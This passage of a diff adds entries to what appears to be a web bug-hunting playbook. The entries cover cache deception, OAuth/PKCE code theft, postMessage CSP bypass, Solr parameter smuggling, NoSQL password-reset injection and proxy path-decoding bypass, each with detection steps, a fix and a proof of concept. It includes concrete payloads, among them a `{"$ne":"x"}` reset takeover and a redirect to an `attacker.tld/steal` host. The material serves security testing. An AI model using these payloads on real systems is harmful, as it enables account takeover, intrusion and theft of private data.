+**Mechanism:** SameSite governs whether a COOKIE rides a cross-site REQUEST; a top-level navigation is explicitly exempt under `Lax`. So an attacker page that auto-navigates (`<meta http-equiv="refresh" content="0;url=…">`, `<a>` fallback) delivers the victim, with credentials, to a URL the attacker will later read cookie-less. The target need not be a per-user JSON endpoint: any page whose HTML carries a token/identity AND is cacheable works, which is usually the homepage/marketing page the CDN was told to cache.
+**Preconditions:** a cacheable page whose body contains a token or identity (`eyJ`, `csrf`, `apiKey`, email); a CDN that keys on the full query string; one victim visit.
+**Detect:** anonymous double-fetch of `/?cb=$RANDOM` shows `X-Cache: HIT`/`Age` on the second; the signed-in body contains the token; `Cache-Control: public`/`s-maxage` on a page with personalisation; a session cookie marked `Lax` (not a blocker).
+**Proof of concept:** send the victim `<meta refresh>` to `/?cb=<uniq>`; then fetch `/?cb=<uniq>` logged out and grep the body for the token.
+**Fix shape:** never cache identity-bearing HTML (`Vary: Cookie` + `private`); strip/hydrate tokens client-side; treat the homepage as per-user when it personalises.
+**Do not report:** a personalised page that returns `private, no-store` and `MISS` under a cookie.
+
+### §17.974 — A KILL SWITCH DOES NOT REACH THE REFERENCES: A MEMBER WHO STORES THE GOVERNED OBJECT'S `sid` ON THEIR OWN ROW SURVIVES THE ADMIN'S DISABLE
+
+**Also known as:** privilege persistence via cloned reference; revocation gap; governance bypass.
+**Mechanism:** admins curate a catalogue object (model, agent, integration, sender ID, price book, template) with an enable/disable control; members hold their own rows that NAME it by a caller-editable id (`sid`, `templateId`, `providerId`, `modelId`). Swapping your row's reference to the governed id makes your row serve the privileged configuration, and the switch only toggles the catalogue entry.
+**Preconditions:** the member may use the resource at least once; a writable row with an editable reference; a PATCH/PUT that accepts a caller-supplied identifier in the body or path.
+**Detect:** `PATCH …/agent_configurations|templates|integrations/{id}` with a body field naming the resource; the request line resolving to the GOVERNED id after the edit; an admin disable that produces no change on a member-side call; a "clone/duplicate/create from" affordance.
+**Proof of concept:** create your own row, PATCH `sid` to the governed id, then have an admin disable the original and re-run your call — it still answers; `GET` the governed id path shows your row.
+**Fix shape:** validate that the referenced id belongs to the caller's entitlement at every use; make the kill switch gate the capability, not the catalogue row; forbid client-supplied identifiers in write paths.
+**Do not report:** a swap that 403s, or a disable that immediately 401s the member's later calls.
+
+### §17.975 — A SCOPE GUARD IS PER-CARRIER: THE FOLDER SANDBOX CHECKS THE NAMESPACE IN THE HEADER, NOT IN THE BODY
+
+**Also known as:** app-folder escape; namespace-swap; restricted OAuth grant bypass.
+**Mechanism:** a third-party app is granted "read/write, only inside its own folder/bucket/prefix". The storage location can be named in more than one place (an `X-…-Namespace` header, a JSON body field, a query parameter, a `parent_id`/`path`). The guard runs on the carrier the vendor documents; the other carriers reach the same resolver unchecked, so the app operates on the whole account.
+**Preconditions:** an OAuth scope expressed as a path/namespace; an API where the namespace is nameable in ≥2 carriers; one ordinary consent (no victim, no second account).
+**Detect:** list one object inside the sandbox (works) → send the namespace in the header (observe 400/403: the guard exists) → send the SAME value in the body/query and diff. A 200 with entries from outside the folder is the bug. Then sweep `list/read/write/copy/delete/share/presign` and the temp-upload endpoint.
+**Proof of concept:** header form `400`; body form `200` returning N private entries; use the platform's share function on one file and fetch the link with no cookie or token; hash-compare the owner's copy, the app-read copy and the anonymous copy — three identical SHA-256s.
+**Fix shape:** resolve the effective namespace once, from the grant, and ignore caller-supplied location arguments; assert the resolved path is under the app's folder at every operation; apply the same check to sharing and presigned URLs.
+**Do not report:** a body form that also 400s; a namespace swap that returns an empty list; a "public" file the owner had already shared.
+
+### §17.976 — WHEN THE SERVER HANDS THE CALLER THE PKCE VERIFIER, PKCE PROTECTS THE ATTACKER
+
+**Also known as:** BFF-issued verifier; prefix-matched `redirect_uri`; `startsWith` where `===` belonged.
+**Mechanism:** a login initiator (`/login/start`, `/auth/authorize`, `/oauth/begin`) returns both an authorize URL and the `codeVerifier`. Whoever calls the initiator chose the `code_challenge`, so the code the victim's browser later delivers is bound to a secret the attacker holds. Combine with a hostname validated by PREFIX (`<legit-host>.<attacker-domain>`) and an authorization server that registers nothing of its own, and the victim's code lands on the attacker. Add `ACAO:*` + `text/plain`-tolerant JSON parsing and the initiator is a CORS simple request — drive-by from any page, no click.
+**Preconditions:** the initiator returns a verifier/challenge; redirect validation is prefix-shaped; the exchange endpoint is reachable without a session; one victim login on the genuine page.
+**Detect:** grep the initiator response for `codeVerifier`/`code_challenge`/`state`; test the redirect validator's SHAPE (`legit.com.attacker.tld`, `legit.com@attacker.tld`, `//attacker.tld`, `/..//attacker.tld`, `%2f%2fattacker.tld`) and read the accepted value back out of the returned URL; POST the exchange with no cookie to test whether it is unauthenticated; check `ACAO` and whether a JSON body is accepted as `text/plain`.
+**Proof of concept:** initiator → 400 on a plain host, 200 on the prefixed host → returned `url` contains `redirect_uri=https://attacker.tld/…&code_challenge=<ours>` → victim logs in → `302 https://attacker.tld/steal?code=…` → exchange with `code`+`codeVerifier` → bearer token; use it against one read-only API.
+**Fix shape:** exact-hostname allowlisting at BOTH the BFF (`hostname ===`) and the authorization server; never return the verifier to the client that requested the flow — bind it to the browser session; authenticate the exchange; no wildcard `ACAO` on an auth initiator; reject JSON bodies sent as `text/plain`.
+**Do not report:** a verifier you obtain only from your own authenticated session; a prefix bypass that returns 400 at the authorization server; a token that cannot be exchanged.
+
+### §17.977 — THE SANDBOXED PREVIEW IS NOT THE BOUNDARY: IT IS THE SENDER
+
+**Also known as:** cross-frame `postMessage` to a trusted library; `srcdoc` origin inheritance; JSONP error-path CSP bypass.
+**Mechanism:** the app sandboxes user HTML in a subframe (correct) and ALSO embeds a third-party widget in the top page whose listener accepts messages without checking `event.origin` and whose settings value can carry markup. The subframe posts a settings upgrade, the top page writes it to `innerHTML`, the markup creates `<iframe srcdoc>` with no `sandbox` attribute — the frame inherits the host origin — and an external script runs; CSP is satisfied by an allow-listed third-party host whose JSONP path echoes the callback before validating it.
+**Preconditions:** a sandboxed HTML/preview surface AND a top-document vendor widget with a `message` listener; the widget's setting reaches an HTML sink; a JS path emitting `srcdoc` without `sandbox`; a `script-src` allow-list containing a JSONP-capable host.
+**Detect:** list top-document scripts, grep each for `addEventListener("message"`; send the vendor's documented type with `targetOrigin:"*"` and `markup`/`layout`/`html`; a DOM change proves no origin check. Then look for `srcdoc` emission with a missing `sandbox`. Then test each allow-listed host's `callback=` with an INVALID name and see whether it is echoed before the error.
+**Proof of concept:** two `top.postMessage({type:"<vendor>#…-message", action:"update-setting", layouts:[{layers:[{markup}]}]},"*")` + `{action:"show"}` → keyboard/dialog renders attacker HTML → `<iframe srcdoc="<script src='https://<allowlisted>/?callback=…;void'>">` → script runs as the host origin → call `/backend-api/…` style authenticated endpoints and exfiltrate one private record through an image request.
+**Fix shape:** `event.origin` + `event.source` checks on every listener; never accept markup as a setting value; escape on render; always set `sandbox` on `srcdoc` frames (and never `allow-same-origin` with `allow-scripts`); keep JSONP-capable hosts off the `script-src` allow-list.
+**Do not report:** a `postMessage` listener that checks `origin`; an `innerHTML` write of inert text; an alert-only PoC with no authenticated API call.
+
+### §17.978 — `&` IS THE INJECTION CHARACTER: SMUGGLE `shards`/`qt`/`stream.body` INTO THE BACKEND'S OWN SEARCH REQUEST
+
+**Also known as:** Solr parameter injection; server-to-server query-string smuggling; search backend as reverse proxy.
+**Mechanism:** the front end decodes your value and splices it into a server-side URL without re-encoding (`"/select?q=" + q + "&fl=…"`). `%26` therefore arrives at the backend as a new parameter: `shards=http://127.0.0.1:8983/solr/<core>` makes the backend a reverse proxy into the internal network and its own admin API; `qt=/update` rewrites the handler; `stream.body=` rewrites the body (`<7.7`); `qt=/…/admin/file?wt=json&file=&contentType=text/plain` lists and reads core-directory files; on vulnerable versions a `RunExecutableListener` + `commit=true` is RCE. If only `q` is encoded, local parameters `{!xmlparser v='<!DOCTYPE …>'}` re-open the same surface (CVE-2017-12629 shape).
+**Preconditions:** a public search/filter field backed by an internal Solr/ES; the value is decoded before splicing; the backend is reachable with no auth (the normal case for an internal cluster).
+**Detect:** send `%26x=1` and `%2526x=1` and watch which one creates a parameter; read the backend's fingerprint from the response (`responseHeader`, `numFound`, `_shards`, `docs`, `RemoteSolrException`, `Expected mime type`); get the version from `/solr/admin/cores?wt=json` before claiming anything.
+**Proof of concept:** `q=<term>%26shards=http://127.0.0.1:8983/solr/<core>` → response served by the internal core; `…%26qt=/<core>/admin/file%3fwt%3djson%26file%3dsolrconfig.xml%26contentType%3dtext/plain` → file body. Add `%26isShard=true` when proxying a body.
+**Fix shape:** URL-encode every user value before splicing; build backend requests with a client (SolrJ) rather than string concatenation; strip `{`/`}` from user data; whitelist `shards`; keep the admin API off the query path.
+**Do not report:** a result-set change with no smuggled parameter; an SSRF callback with no returned body; `stream.body` on a version where it is disabled.
+
+### §17.979 — THE TOKEN CHECK IS A DATABASE QUESTION, SO AN OPERATOR ANSWERS IT: `{"$ne":"x"}` IN THE RESET BODY, WITH THE PENDING TOKEN THE ATTACKER MINTED
+
+**Also known as:** NoSQLi possession-proof bypass; attacker-minted precondition; `findOne` operator injection.
+**Mechanism:** the reset handler destructures `{email, token, password}` from a JSON body and puts `token` straight into a Mongo filter (`{'resetTokens.token': token, 'resetTokens.expires':{$gt:now}}`). `body-parser` keeps objects as objects, so `{"$ne":"x"}` matches any stored token. Because the attacker can TRIGGER the reset for the victim's address, the "a token exists" precondition is attacker-controlled, and the `expires` clause then works by itself.
+**Preconditions:** JSON body parsed into an object; no `typeof === 'string'` assertion; the reset can be requested by anyone for any address; the handler writes the new password on a match.
+**Detect:** baseline `token:"wrong"`; then `{"$ne":"x"}`, `{"$gt":""}`, `{"$regex":"^"}`, `{"$exists":true}`; diff status/error text and test the login afterwards. Try bracket form `token[$ne]=x` for `qs`-parsed stacks. Apply the same to `otp`, `code`, `inviteCode`, `verifyToken`.
+**Proof of concept:** `POST /resetpassword/reset {"email":"victim@t","token":{"$ne":"x"},"password":"Hacked123"}` after triggering a reset for `victim@t` → 200 → login with `Hacked123`.
+**Fix shape:** assert types before any query; compare tokens with a constant-time string equality against a hashed value; bind the reset to its own row id; keep "expired" and "invalid" indistinguishable.
+**Do not report:** an operator that returns 400; a match that only works on your own account; a login-only `$ne` bypass (already recorded as V-13).
+
+### §17.980 — THE PROXY AUTHENTICATES THE RAW PATH, THE BACKEND ROUTES THE DECODED ONE
+
+**Also known as:** `/%73so` gate bypass; auth_request differential; unverified-claims backend.
+**Mechanism:** the SSO reverse proxy (`auth_request`, oauth2-proxy, ForwardAuth) matches a path PREFIX on the raw URI; the application decodes `%XX` and routes. `/%73so` is not `/sso` to the proxy and is `/sso` to the app, so the protected handler runs with no session. It becomes P1 only when the handler also authorises on claims it does not verify (a client-supplied token/header/body field), which turns "no authentication" into "administrator".
+**Preconditions:** a protected path behind a path-matching proxy; a backend that percent-decodes before routing (most); a handler that reads identity from a caller-supplied token rather than a verified session.
+**Detect:** for each protected segment send `/%73so`, `/s%73o`, `/ss%6f`, `/%2e/sso`, `//sso`, `/./sso`, `/sso/..;/` and compare against the raw path (a `200`/`500` where the raw path `302`s is the bypass). Then replay the bypassed request with no token, a made-up token, and a token whose claims you edited but signature you did not, plus `alg:none`.
+**Proof of concept:** raw `/sso/key/generate` → 302 to the IdP; `/%73so/key/generate` → 200 carrying the plaintext master/admin credential; use it read-only for one API call to prove reach.
+**Fix shape:** normalise AND decode the path at the edge before matching; match the decoded canonical path in the proxy; verify token signatures and issuer inside the app; never authorise on identity claims the caller can set.
+**Do not report:** an encoded path that still 302s; a bypass to a handler that returns only public data; a `//`/`/../` variant that any normaliser collapses identically.
